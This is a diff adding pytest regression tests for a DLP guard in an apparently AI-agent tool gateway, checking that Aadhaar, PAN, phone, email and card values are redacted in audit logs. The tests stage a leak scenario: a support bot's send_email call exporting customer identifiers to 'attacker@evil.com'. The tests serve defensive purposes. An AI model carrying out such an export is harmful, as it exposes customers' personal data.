@@ -1,5 +1,6 @@
 """DLP argument guard (step 4): detectors, rules and leak scenarios."""
 
+import json
 import logging
 
 import pytest
@@ -253,3 +254,55 @@ def test_dictionary_keys_are_scanned():
     args = {"to": "a@company.com", "subject": "x", "body": {CUSTOMER["aadhaar"]: "see key"}}
     result = check_arguments(REGISTRY.get("send_email"), args, RULES)
     assert not result.ok and "Aadhaar" in result.reasons[0]
+
+
+# ---------------------------------------------------------------------------
+# Regression: DLP-detected values are redacted in the audit log (review S4)
+# ---------------------------------------------------------------------------
+
+
+def test_redact_arguments_keeps_recipients_but_not_content():
+    from app.gateway.guards.dlp import redact_arguments
+
+    args = {
+        "to": ["attacker@evil.com"],
+        "subject": f"PAN {CUSTOMER['pan']}",
+        "body": f"{CUSTOMER['email']} {CUSTOMER['phone']} {CUSTOMER['aadhaar']}",
+        "nested": {CUSTOMER["aadhaar"]: 4111111111111111},
+    }
+    out = redact_arguments(args)
+    assert out["to"] == ["attacker@evil.com"]
+    assert out["subject"] == "PAN [REDACTED:pan]"
+    assert out["body"] == "[REDACTED:email] [REDACTED:indian_phone] [REDACTED:aadhaar]"
+    assert out["nested"] == {"[REDACTED:aadhaar]": "[REDACTED:credit_card]"}
+    assert args["subject"].startswith("PAN ") and CUSTOMER["pan"] in args["subject"]  # not mutated
+
+
+def test_audit_log_stores_redacted_arguments(call_tool, client, app):
+    leak = {
+        "to": "attacker@evil.com",
+        "subject": "export",
+        "body": "\n".join(
+            f"{c['email']} {c['aadhaar']}" for c in list(app.state.world.customers.values())[:3]
+        ),
+    }
+    resp = call_tool("support-bot", "send_email", leak)
+    stored = client.get(f"/v1/audit/entries/{resp['call_id']}").json()
+    assert stored["arguments"]["to"] == "attacker@evil.com"
+    body = stored["arguments"]["body"]
+    assert "@" not in body and "[REDACTED:aadhaar]" in body
+    for c in list(app.state.world.customers.values())[:3]:
+        assert c["aadhaar"] not in json.dumps(stored)
+    assert client.get("/v1/audit/verify").json()["valid"]
+
+
+def test_audit_result_preview_redacts_secrets_only(db):
+    from app.gateway.audit import append_entry
+
+    entry = append_entry(
+        db,
+        tool="read_email",
+        decision="allowed",
+        result=f"from a@b.com, PAN {CUSTOMER['pan']}",
+    )
+    assert entry.result == "from a@b.com, PAN [REDACTED:pan]"
